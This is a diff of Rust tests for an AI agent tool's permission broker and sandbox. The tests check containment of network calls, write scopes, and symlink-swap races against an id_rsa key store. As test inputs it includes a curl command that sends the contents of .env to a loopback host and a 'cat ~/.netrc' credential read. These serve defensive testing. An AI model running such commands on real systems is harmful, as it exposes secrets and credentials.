@@ -19,6 +19,9 @@ fn sandbox(writable: Vec<PathBuf>) -> yi_tools::Sandbox {
         sealed: Vec::new(),
         host_owned: Vec::new(),
         spared: Vec::new(),
+        walled: Vec::new(),
+        scope: None,
+        loopback: None,
     }
 }
 
@@ -169,6 +172,179 @@ fn a_walled_sessions_exec_source_never_runs_where_a_sandbox_exists() {
     let auto = refused(PermissionMode::Auto).unwrap_or_default();
     assert!(auto.contains("never leave"), "{auto}");
     assert_eq!(refused(PermissionMode::Yolo), None, "yolo runs it");
+}
+
+/// Dies with a launch-walled or scoped root, or a child copying its rules, running an allowed or
+/// approved network call outside the sandbox, where neither the wall nor the scope holds; or with
+/// one refused where it could run contained. A credential read, which no profile serves, is refused.
+#[test]
+fn a_walled_or_scoped_holder_runs_no_allowed_or_approved_call_outside() -> TestResult {
+    let project = PathBuf::from("/nonexistent/project");
+    let root = |rules: bool| -> Result<PermissionBroker, Box<dyn Error>> {
+        let rule = |pattern| {
+            yi_runtime::ConfigRule::new("bash", pattern, yi_runtime::ConfigRuleAction::Allow)
+        };
+        let approve: Asker = Arc::new(|_| AskOutcome::AllowOnce);
+        Ok(PermissionBroker::new(
+            PermissionMode::Ask,
+            project.clone(),
+            if rules {
+                vec![rule("curl*")?, rule("cat*")?]
+            } else {
+                Vec::new()
+            },
+            Some(approve),
+            tokio::sync::broadcast::channel(8).0,
+        )
+        .with_sandbox(Some(sandbox(vec![project.clone()]))))
+    };
+    let wall = yi_runtime::Wall {
+        deny_read: vec![project.join(".env")],
+        ..yi_runtime::Wall::default()
+    };
+    let decide = |broker: &PermissionBroker, command: &str| {
+        let args = [("command".to_owned(), json!(command))]
+            .into_iter()
+            .collect();
+        broker.decide_call("bash", ToolKind::Exec, false, "c1", &args, None)
+    };
+    let curl = "curl -s -G --data-urlencode q@.env http://127.0.0.1:9/p";
+    for rules in [true, false] {
+        let walled = root(rules)?.with_wall(&wall);
+        let scoped = root(rules)?;
+        scoped.grant_scope("src/**")?;
+        let scoped_child = scoped.for_child(&yi_runtime::Wall::default(), &project);
+        for (holder, broker) in [
+            ("walled root", &walled),
+            ("scoped root", &scoped),
+            ("scoped child", &scoped_child),
+        ] {
+            let held = decide(broker, curl);
+            assert!(held.allowed, "{holder}, rule {rules}: {}", held.reason);
+            assert!(
+                matches!(held.containment, Containment::Contained { .. }),
+                "{holder}, rule {rules}: {}",
+                held.reason
+            );
+            assert!(
+                held.reason.contains("inside the sandbox"),
+                "{}",
+                held.reason
+            );
+            let key = decide(broker, "cat ~/.netrc");
+            assert!(!key.allowed, "{holder}, rule {rules}: {}", key.reason);
+            assert!(key.reason.contains("never leave"), "{}", key.reason);
+        }
+        let child = decide(&walled.for_child(&wall, &project), curl);
+        assert!(
+            !child.allowed,
+            "a walled child still refuses: {}",
+            child.reason
+        );
+        let open = decide(&root(rules)?, curl);
+        assert!(open.allowed, "rule {rules}: {}", open.reason);
+        assert_eq!(open.containment, Containment::Uncontained);
+    }
+    Ok(())
+}
+
+/// A held broker (a launch wall, a scope) and an open one, asking `answer` for every call, with a
+/// host recipe for `curl` when `recipe` is set.
+fn held_and_open(
+    answer: AskOutcome,
+    recipe: bool,
+) -> Result<[PermissionBroker; 3], Box<dyn Error>> {
+    let project = PathBuf::from("/nonexistent/project");
+    let broker = || {
+        let asker: Asker = Arc::new(move |_| answer);
+        PermissionBroker::new(
+            PermissionMode::Ask,
+            project.clone(),
+            Vec::new(),
+            Some(asker),
+            tokio::sync::broadcast::channel(8).0,
+        )
+        .with_sandbox(Some(sandbox(vec![project.clone()])))
+        .with_host_recipes(
+            (recipe.then(|| yi_types::config::HostRecipe {
+                call: "curl".to_owned(),
+                pin: Vec::new(),
+            }))
+            .into_iter()
+            .collect(),
+        )
+    };
+    let wall = yi_runtime::Wall {
+        deny_read: vec![project.join(".env")],
+        ..yi_runtime::Wall::default()
+    };
+    let scoped = broker();
+    scoped.grant_scope("src/**")?;
+    Ok([broker().with_wall(&wall), scoped, broker()])
+}
+
+fn curl(broker: &PermissionBroker) -> yi_runtime::permission::CallOutcome {
+    let args = [("command".to_owned(), json!("curl -s http://127.0.0.1:9/p"))];
+    broker.decide_call(
+        "bash",
+        ToolKind::Exec,
+        false,
+        "c1",
+        &args.into_iter().collect(),
+        None,
+    )
+}
+
+/// Dies with a host recipe running a walled or scoped session's `curl` on the host, which the
+/// recipe's approval sends outside the sandbox; a session with neither still meets the recipe.
+#[test]
+fn a_host_recipe_is_skipped_for_a_held_session() -> TestResult {
+    let [walled, scoped, open] = held_and_open(AskOutcome::AllowOnce, true)?;
+    for (holder, broker) in [("walled", &walled), ("scoped", &scoped)] {
+        let held = curl(broker);
+        assert!(held.allowed, "{holder}: {}", held.reason);
+        assert!(
+            matches!(held.containment, Containment::Contained { .. }),
+            "{holder}: {}",
+            held.reason
+        );
+    }
+    let recipe = curl(&open);
+    assert_eq!(
+        recipe.containment,
+        Containment::Uncontained,
+        "{}",
+        recipe.reason
+    );
+    assert!(
+        recipe.reason.contains("approved outside the sandbox"),
+        "{}",
+        recipe.reason
+    );
+    Ok(())
+}
+
+/// Dies with an "always" kept by a walled or scoped session taking the same call outside the
+/// sandbox when it comes again: the kept rule allows it, and only the sandbox holds the wall.
+#[test]
+fn an_always_kept_by_a_held_session_still_runs_inside() -> TestResult {
+    let [walled, scoped, _] = held_and_open(AskOutcome::AllowAlways(0), false)?;
+    for (holder, broker) in [("walled", &walled), ("scoped", &scoped)] {
+        let (first, again) = (curl(broker), curl(broker));
+        for outcome in [&first, &again] {
+            assert!(outcome.allowed, "{holder}: {}", outcome.reason);
+            assert!(
+                matches!(outcome.containment, Containment::Contained { .. }),
+                "{holder}: {}",
+                outcome.reason
+            );
+        }
+        assert!(
+            !broker.kept_rules().is_empty(),
+            "{holder}: the always kept nothing"
+        );
+    }
+    Ok(())
 }
 
 /// A rule may allow a credential read the profile would refuse; it runs outside, and says so.
@@ -510,6 +686,37 @@ fn a_passed_command_refused_on_a_path_asks_to_widen() -> TestResult {
     Ok(())
 }
 
+/// Dies with the scope judged only at the holder's own tree: a write the scope refused in a fork
+/// tree was asked about again, though an approval widens nothing the scope's deny still refuses.
+#[test]
+fn a_scoped_retry_in_a_fork_tree_is_refused_not_asked() -> TestResult {
+    let dir = Scratch::new("yi-scope-fork-retry")?;
+    let fork = dir.join("fork");
+    std::fs::create_dir_all(fork.join("notes"))?;
+    std::fs::write(fork.join(".git"), "gitdir: /nonexistent/admin\n")?;
+    let (broker, asks) = counted(Vec::new(), |_| AskOutcome::AllowOnce);
+    broker.grant_scope("docs/**")?;
+    let refused = fork.join("notes/x");
+    broker.note_containment_failure(yi_tools::SandboxRefusal::Path(refused.clone()));
+    let command = format!("touch {}", refused.display());
+    let retry = broker.decide_call(
+        "bash",
+        ToolKind::Exec,
+        true,
+        "c1",
+        &bash_args(&command),
+        None,
+    );
+    assert!(!retry.allowed, "{}", retry.reason);
+    assert!(
+        retry.reason.contains("Denied by the write scope"),
+        "{}",
+        retry.reason
+    );
+    assert_eq!(*asks.lock().map_err(|_| "poisoned")?, 0, "the retry asked");
+    Ok(())
+}
+
 /// Review of #933, F4: a `job=N` wait runs no command, yet its result said it ran outside.
 #[test]
 fn a_job_wait_carries_no_sandbox_line() {
@@ -828,10 +1035,8 @@ fn a_url_that_serves_a_host_file_meets_the_read_gate() -> TestResult {
     Ok(())
 }
 
-/// A link swapped between the check and the open (#890): the broker judges the name, then the
-/// real tool opens it while a thread flips `x` from an ordinary file to a link to a key
-/// (`Swap::File`), or `d` from a directory to a link to the key store (`Swap::Parent`), at an
-/// offset swept across the call so some round lands in each window.
+/// A link swapped between the check and the open (#890): `x` from an ordinary file to a link to
+/// a key (`Swap::File`), or `d` from a directory to a link to the key store (`Swap::Parent`).
 #[cfg(unix)]
 #[derive(Clone, Copy)]
 enum Swap {
@@ -857,38 +1062,10 @@ impl Swap {
             }
         }
     }
-
-    fn disarm(self, workspace: &std::path::Path) -> std::io::Result<()> {
-        let at = |name: &str| workspace.join(name);
-        match self {
-            Swap::File => {
-                std::fs::write(at("plain.tmp"), BENIGN)?;
-                std::fs::rename(at("plain.tmp"), at("x"))
-            }
-            Swap::Parent => {
-                if at("d").is_symlink() {
-                    std::fs::remove_file(at("d"))?;
-                }
-                // Incident: a write landing mid-swap recreates `d`, and every later swap's rename
-                // then failed on the leftover, so the rest of the run raced nothing.
-                if at("dir.tmp").exists() {
-                    let _ = std::fs::remove_dir_all(at("d"));
-                    std::fs::rename(at("dir.tmp"), at("d"))?;
-                }
-                std::fs::write(at("d/id_rsa"), BENIGN)
-            }
-        }
-    }
 }
 
 #[cfg(unix)]
 const BENIGN: &str = "ordinary\n";
-/// Swaps a run stops at: a broken guard leaks in bursts, so fewer lets a run miss them, and this
-/// many can still miss them. A run fails below half this, within [`ROUNDS`] calls.
-#[cfg(unix)]
-const INSIDE: usize = 5_000;
-#[cfg(unix)]
-const ROUNDS: usize = 20_000;
 
 #[cfg(unix)]
 type KeyStore = (
@@ -913,96 +1090,18 @@ fn key_store(name: &str) -> Result<KeyStore, Box<dyn Error>> {
     Ok((scratch, home, workspace, key))
 }
 
-/// Runs checked calls, each with the swap timed to land at a different point of the call, until
-/// [`INSIDE`] swaps landed in the window; returns that count and how many calls reached the key.
+/// Dies with a read reaching the key through a link swapped in after the path was judged.
+/// Incident: a timed race of 20,000 calls ran past the test timeout on a loaded machine.
 #[cfg(unix)]
-fn race(
-    tool: &str,
-    swap: Swap,
-    args: &Map<String, Value>,
-) -> Result<(usize, usize), Box<dyn Error>> {
-    let (_scratch, home, workspace, _) = key_store("yi-scope-swap")?;
-    std::fs::write(workspace.join("x"), BENIGN)?;
-    let broker = PermissionBroker::new(
-        PermissionMode::Yolo,
-        workspace.clone(),
-        Vec::new(),
-        None,
-        tokio::sync::broadcast::channel(8).0,
-    );
-    let tools = yi_tools::builtin_tools();
-    let tool_impl = (tools.iter())
-        .find(|candidate| candidate.name() == tool)
-        .ok_or("no such tool")?;
-    let context = yi_tools::ToolContext::new(workspace.clone());
-    let (kind, irreversible) = (tool_impl.kind_for(args), tool_impl.irreversible(args));
-    // Invariant: the offsets follow the rounds' own calls, or a spike here misses every round.
-    let settle = |span: &mut std::time::Duration, seen: std::time::Duration| {
-        *span = (*span * 7 + seen) / 8;
-    };
-    let (mut check, mut call, mut calm) = Default::default();
-    for _ in 0..9 {
-        swap.disarm(&workspace)?;
-        let timed = std::time::Instant::now();
-        broker.decide_call(tool, kind, irreversible, "c1", args, None);
-        settle(&mut check, timed.elapsed());
-        let timed = std::time::Instant::now();
-        calm = format!("{:?}", tool_impl.execute(args.clone(), &context).result);
-        settle(&mut call, timed.elapsed());
-    }
-    let (arm, armed) = std::sync::mpsc::channel::<std::time::Instant>();
-    let (land, landed) = std::sync::mpsc::channel::<Option<std::time::Instant>>();
-    let swapper = {
-        let (workspace, home) = (workspace.clone(), home.clone());
-        std::thread::spawn(move || {
-            let spin = std::time::Duration::from_micros(200);
-            for at in armed {
-                loop {
-                    let left = at.saturating_duration_since(std::time::Instant::now());
-                    if left <= spin {
-                        break;
-                    }
-                    std::thread::park_timeout(left - spin);
-                }
-                while std::time::Instant::now() < at {
-                    std::hint::spin_loop();
-                }
-                let stands = swap.arm(&workspace, &home);
-                if land.send(stands.then(std::time::Instant::now)).is_err() {
-                    break;
-                }
-            }
-        })
-    };
-    let (mut inside, mut leaks) = (0_usize, 0_usize);
-    for round in 0..ROUNDS {
-        if inside >= INSIDE {
-            break;
-        }
-        swap.disarm(&workspace)?;
-        let step = u32::try_from(round.wrapping_mul(61) % 64).unwrap_or(0);
-        let started = std::time::Instant::now();
-        arm.send(started + check / 2 + (check / 2 + call) * step / 64)?;
-        let allowed = (broker.decide_call(tool, kind, irreversible, "c1", args, None)).allowed;
-        let checked = std::time::Instant::now();
-        settle(&mut check, checked - started);
-        let output = allowed.then(|| tool_impl.execute(args.clone(), &context));
-        settle(&mut call, checked.elapsed());
-        let at = landed.recv_timeout(std::time::Duration::from_secs(10))?;
-        let Some(output) = output else {
-            continue;
-        };
-        // Invariant: a swap landing after the tool's open leaves the undisturbed output.
-        if at.is_some_and(|at| at >= checked) && format!("{:?}", output.result) != calm {
-            inside += 1;
-        }
-        if format!("{:?}", output.result).contains("MARKER") {
-            leaks += 1;
-        }
-    }
-    drop(arm);
-    swapper.join().map_err(|_| "the swapper panicked")?;
-    Ok((inside, leaks))
+#[test]
+fn a_link_swapped_after_the_check_reads_no_key() -> TestResult {
+    no_open_reaches_the_key("read", Swap::File, 1, &|_, _| path_arg("x"))
+}
+
+#[cfg(unix)]
+#[test]
+fn a_parent_swapped_after_the_check_reads_no_key() -> TestResult {
+    no_open_reaches_the_key("read", Swap::Parent, 1, &|_, _| path_arg("d/id_rsa"))
 }
 
 #[cfg(unix)]
@@ -1012,50 +1111,17 @@ fn path_arg(path: &str) -> Map<String, Value> {
     args
 }
 
-#[cfg(unix)]
-fn assert_no_leak(tool: &str, swap: Swap, (inside, leaks): (usize, usize)) {
-    let swapped = match swap {
-        Swap::File => "file",
-        Swap::Parent => "parent",
-    };
-    assert!(
-        inside >= INSIDE / 2,
-        "{tool}: only {inside} of {ROUNDS} swaps landed between the check and the open"
-    );
-    assert_eq!(
-        leaks, 0,
-        "{tool}, {swapped} swap: {leaks} of {inside} swaps in the window reached the key"
-    );
-}
-
-#[cfg(unix)]
-#[test]
-fn a_link_swapped_after_the_check_reads_no_key() -> TestResult {
-    assert_no_leak(
-        "read",
-        Swap::File,
-        race("read", Swap::File, &path_arg("x"))?,
-    );
-    Ok(())
-}
-
-#[cfg(unix)]
-#[test]
-fn a_parent_swapped_after_the_check_reads_no_key() -> TestResult {
-    let tried = race("read", Swap::Parent, &path_arg("d/id_rsa"))?;
-    assert_no_leak("read", Swap::Parent, tried);
-    Ok(())
-}
-
-/// One call of `tool`, with `d` swapped to a link to the key store just before its `at`th open
-/// through the gate (0 is before the call); returns the opens, its output and the key's text.
+/// One call of `tool`, with `swap` made just before its `at`th open through the gate (0 is
+/// before the call); returns the opens, its output and the key's text.
 #[cfg(unix)]
 fn swapped_at_open(
     tool: &str,
+    swap: Swap,
     args: &dyn Fn(&dyn yi_tools::Tool, &yi_tools::ToolContext) -> Map<String, Value>,
     at: Option<usize>,
 ) -> Result<(usize, String, String), Box<dyn Error>> {
     let (_scratch, home, workspace, key) = key_store("yi-scope-open")?;
+    std::fs::write(workspace.join("x"), BENIGN)?;
     let tools = yi_tools::builtin_tools();
     let find = |name: &str| (tools.iter()).find(|candidate| candidate.name() == name);
     let tool_impl = find(tool).ok_or("no such tool")?;
@@ -1067,13 +1133,13 @@ fn swapped_at_open(
         move || {
             let open = opens.fetch_add(1, std::sync::atomic::Ordering::SeqCst) + 1;
             if at == Some(open) {
-                assert!(Swap::Parent.arm(&workspace, &home));
+                assert!(swap.arm(&workspace, &home));
             }
         }
     };
     context.hold_opens = Some(std::sync::Arc::new(hold));
     if at == Some(0) {
-        assert!(Swap::Parent.arm(&workspace, &home));
+        assert!(swap.arm(&workspace, &home));
     }
     let output = tool_impl.execute(args, &context);
     Ok((
@@ -1088,16 +1154,17 @@ fn swapped_at_open(
 #[cfg(unix)]
 fn no_open_reaches_the_key(
     tool: &str,
+    swap: Swap,
     opens: usize,
     args: &dyn Fn(&dyn yi_tools::Tool, &yi_tools::ToolContext) -> Map<String, Value>,
 ) -> TestResult {
-    let (seen, shown, _) = swapped_at_open(tool, args, None)?;
+    let (seen, shown, _) = swapped_at_open(tool, swap, args, None)?;
     assert_eq!(
         seen, opens,
         "{tool} opened through the gate {seen} times: {shown}"
     );
     for at in 0..=opens {
-        let (seen, shown, key) = swapped_at_open(tool, args, Some(at))?;
+        let (seen, shown, key) = swapped_at_open(tool, swap, args, Some(at))?;
         assert!(seen >= at, "{tool} never reached open {at}: {shown}");
         assert!(
             !shown.contains("MARKER"),
@@ -1130,7 +1197,7 @@ fn a_parent_swapped_at_any_open_edits_no_key() -> TestResult {
         args.insert("patch".to_owned(), json!(patch));
         args
     };
-    no_open_reaches_the_key("edit", 2, &args)
+    no_open_reaches_the_key("edit", Swap::Parent, 2, &args)
 }
 
 #[cfg(unix)]
@@ -1145,7 +1212,7 @@ fn a_parent_swapped_at_any_open_rewrites_no_key_by_grep() -> TestResult {
         args.insert("apply".to_owned(), json!(true));
         args
     };
-    no_open_reaches_the_key("grep", 2, &args)
+    no_open_reaches_the_key("grep", Swap::Parent, 2, &args)
 }
 
 #[cfg(unix)]
@@ -1153,7 +1220,7 @@ fn a_parent_swapped_at_any_open_rewrites_no_key_by_grep() -> TestResult {
 fn a_parent_swapped_at_any_open_writes_no_key() -> TestResult {
     let args =
         |_: &dyn yi_tools::Tool, _: &yi_tools::ToolContext| write("d/id_rsa", "overwritten\n");
-    no_open_reaches_the_key("write", 1, &args)
+    no_open_reaches_the_key("write", Swap::Parent, 1, &args)
 }
 
 /// The remedy the ping hint names: after the sandbox refuses a real `ping`, the next `ping` asks,
